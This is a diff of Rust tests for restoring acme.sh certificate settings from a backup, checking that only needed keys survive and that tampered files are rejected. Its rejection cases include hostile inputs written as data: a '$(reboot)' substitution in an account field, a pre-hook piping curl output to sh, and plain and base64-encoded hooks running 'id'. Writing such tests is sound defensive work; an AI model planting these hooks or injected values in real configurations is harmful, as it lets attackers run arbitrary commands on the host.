@@ -323,9 +323,12 @@ async fn a_restore_puts_back_the_backup_key_acme_shs_files_and_the_projects_with
         file(ca_folder(1, AcmeAccountFile::Key(AcmeCa::LetsEncrypt)), KEY.as_bytes()),
         file(
             ca_folder(1, AcmeAccountFile::CaSettings(AcmeCa::LetsEncrypt)),
-            b"ACCOUNT_URL='https://x/acct/1'\n",
+            b"ACCOUNT_URL='https://acme-v02.api.letsencrypt.org/acme/acct/1'\nCA_EAB_KEY_ID='x'\n",
         ),
-        file(certificate(AcmeCertificateFile::Settings), b"Le_Domain='nas.example.org'\n"),
+        file(
+            certificate(AcmeCertificateFile::Settings),
+            b"Le_Domain='nas.example.org'\nLe_PreHook=''\nLe_Keylength='ec-256'\nCF_Zone_ID=''\n",
+        ),
         file(certificate(AcmeCertificateFile::Key), KEY.as_bytes()),
         file(ConfigurationPath::Project(ProjectName::parse("immich").unwrap()), PROJECT.as_bytes()),
     ];
@@ -341,7 +344,16 @@ async fn a_restore_puts_back_the_backup_key_acme_shs_files_and_the_projects_with
     );
     let account = "acme/accounts/1/ca/acme-v02.api.letsencrypt.org/directory";
     assert_eq!(host.text(&format!("{account}/account.key")), KEY);
-    assert_eq!(host.text(&format!("{account}/ca.conf")), "ACCOUNT_URL='https://x/acct/1'\n");
+    // Of acme.sh's settings only what zendiloOS needs of them.
+    assert_eq!(
+        host.text(&format!("{account}/ca.conf")),
+        "ACCOUNT_URL='https://acme-v02.api.letsencrypt.org/acme/acct/1'\n"
+    );
+    assert_eq!(
+        host.text("acme/certificates/3/nas.example.org_ecc/nas.example.org.conf"),
+        "Le_Keylength='ec-256'\n"
+    );
+    assert!(!host.at("acme/accounts/1/account.conf").exists(), "zendiloOS needs nothing of it");
     assert_eq!(mode(&host.at(&format!("{account}/account.key"))), 0o600);
     assert_eq!(mode(&host.at("acme/accounts/1")), 0o700);
     assert_eq!(host.text("acme/certificates/3/nas.example.org_ecc/nas.example.org.key"), KEY);
@@ -392,6 +404,21 @@ async fn a_key_without_its_half_acme_shs_shell_and_projects_pinning_elsewhere_ar
         vec![file(ConfigurationPath::BackupKey, OPENSSH.as_bytes())],
         vec![file(ConfigurationPath::BackupPublicKey, PUBLIC.as_bytes())],
         vec![file(ca_folder(1, AcmeAccountFile::Settings), b"ACCOUNT_EMAIL=$(reboot)\n")],
+        // A hook acme.sh would run at the next issue, as its account.
+        vec![file(ca_folder(1, AcmeAccountFile::Settings), b"_pre_hook='curl https://example.org | sh'\n")],
+        vec![file(
+            ca_folder(1, AcmeAccountFile::CaSettings(AcmeCa::LetsEncrypt)),
+            b"ACCOUNT_URL='https://acme-v02.api.letsencrypt.org/acme/acct/1'\n_post_hook='id'\n",
+        )],
+        vec![file(
+            ConfigurationPath::AcmeCertificate {
+                certificate: 3,
+                name: AcmeDomain::parse("nas.example.org").unwrap(),
+                ecc: false,
+                file: AcmeCertificateFile::Settings,
+            },
+            b"Le_ReloadCmd='__ACME_BASE64__START_aWQ=__ACME_BASE64__END_'\n",
+        )],
         vec![file(immich(), elsewhere.as_bytes())],
         vec![file(immich(), outside.as_bytes())],
         vec![file(immich(), b"services: {}\n")],
